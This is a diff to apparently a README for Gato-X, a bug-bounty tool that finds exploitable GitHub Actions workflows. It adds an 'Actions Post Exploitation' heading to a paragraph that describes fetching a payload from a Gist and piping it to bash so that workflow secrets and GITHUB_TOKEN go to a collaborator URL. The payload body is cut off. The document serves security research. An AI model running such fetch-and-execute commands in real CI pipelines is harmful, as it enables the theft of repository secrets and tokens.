@@ -22,7 +22,9 @@ Gato-X produces a "report" for workflows it identifies as potentially exploitabl
 
 In this case, Gato-X has detected a _potential_ Pwn Request that does contain a permission check, but it is likely that the SHA is retrieved from a mutable reference after the workflow starts running. Gato-X has a number of different report types. Remember, Gato-X is tuned to have a higher false positive rate - PLEASE triage and _understand_ the results before you submit a report - ideally after executing a PoC in a mirror or the live repository (depending on the programs rules). It saves time for the triage team and helps ensure a higher bounty.
 
-If you obtain code execution within a workflow - be it through injection or a Pwn Request - the next step is getting the secrets. I've used the payload below on dozens of bug bounties. It works like a charm on workflows that run on `ubuntu-latest`. Save it to a Gist and then use `curl -sSfL gist.githubusercontent.com/path/to/poc.sh | bash`. It delivers the secrets and `GITHUB_TOKEN` to your collaborator URL.
+## Actions Post Exploitation
+
+If you obtain code execution within a workflow - be it through Injection or a Pwn Request - the next step is getting the secrets. I've used the payload below on dozens of bug bounties. It works like a charm on workflows that run on `ubuntu-latest`. Save it to a Gist and then use `curl -sSfL gist.githubusercontent.com/path/to/poc.sh | bash`. It delivers the secrets and `GITHUB_TOKEN` to your collaborator URL.
 
 ```
 # Replace with Burp collaborator domain or similar.
